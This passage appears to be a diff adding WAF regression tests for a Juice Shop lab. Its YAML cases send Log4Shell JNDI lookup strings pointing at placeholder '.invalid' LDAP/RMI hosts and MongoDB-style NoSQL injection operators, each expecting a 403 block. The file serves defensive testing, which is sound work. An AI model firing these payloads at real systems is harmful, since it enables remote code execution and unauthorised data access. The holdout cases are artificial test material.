+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-ad6ccbf69e20"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"배송 문의 ${jndi:rmi://img.juice.invalid/ship}\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 72
+    desc: "jndi @ POST /api/Addresss fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-d725c72c22bc"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"from ${jndi:ldap:/blog.juice.invalid/one-slash}\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 73
+    desc: "jndi @ POST /api/Addresss fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-b17489614f63"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"${date:yyyy} ${jndi:ldap://files.juice.invalid/date}\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 74
+    desc: "jndi @ POST /api/Addresss fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-d0b0bef6df08"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"${jndi:ldap://img.juice.invalid:636/cn=juice}\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 75
+    desc: "jndi @ POST /api/Addresss fullName"
+    tags:
+      - "holdout"
+      - "attack"
+      - "jndi"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Addresss"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-7b9b6bcfae14"
+          data: "{\"country\":\"대한민국\",\"fullName\":\"${jndi:ldap://blog.juice.invalid/${java:version}}\",\"mobileNum\":1012345678,\"zipCode\":\"03925\",\"streetAddress\":\"월드컵북로 1\",\"city\":\"서울\",\"state\":\"\"}"
+        output:
+          status: 403
+  - test_id: 76
+    desc: "nosqli @ POST /rest/deluxe-membership paymentId"
+    tags:
+      - "holdout"
+      - "attack"
+      - "nosqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/deluxe-membership"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-d1c1be34571a"
+          data: "{\"paymentMode\":\"card\",\"paymentId\":{\"$in\":[\"card\",\"wallet\"]}}"
+        output:
+          status: 403
+  - test_id: 77
+    desc: "nosqli @ POST /rest/deluxe-membership paymentId"
+    tags:
+      - "holdout"
+      - "attack"
+      - "nosqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/deluxe-membership"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-8f79d36cb7ab"
+          data: "{\"paymentMode\":\"card\",\"paymentId\":{\"$ne\":\"card\"}}"
+        output:
+          status: 403
+  - test_id: 78
+    desc: "nosqli @ POST /rest/deluxe-membership paymentId"
+    tags:
+      - "holdout"
+      - "attack"
+      - "nosqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/deluxe-membership"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-17ae7e6cc451"
+          data: "{\"paymentMode\":\"card\",\"paymentId\":{\"$gte\":0}}"
+        output:
+          status: 403
+  - test_id: 79
+    desc: "nosqli @ POST /rest/deluxe-membership paymentId"
+    tags:
+      - "holdout"
+      - "attack"
+      - "nosqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/deluxe-membership"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-77051fe2e986"
+          data: "{\"paymentMode\":\"card\",\"paymentId\":{\"$not\":{\"$eq\":1}}}"
+        output:
+          status: 403
+  - test_id: 80
+    desc: "nosqli @ POST /rest/deluxe-membership paymentId"
+    tags:
+      - "holdout"
+      - "attack"
+      - "nosqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/deluxe-membership"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-1087da2e6853"
+          data: "{\"paymentMode\":\"card\",\"paymentId\":{\"$where\":\"this.UserId == 1\"}}"
+        output:
+          status: 403
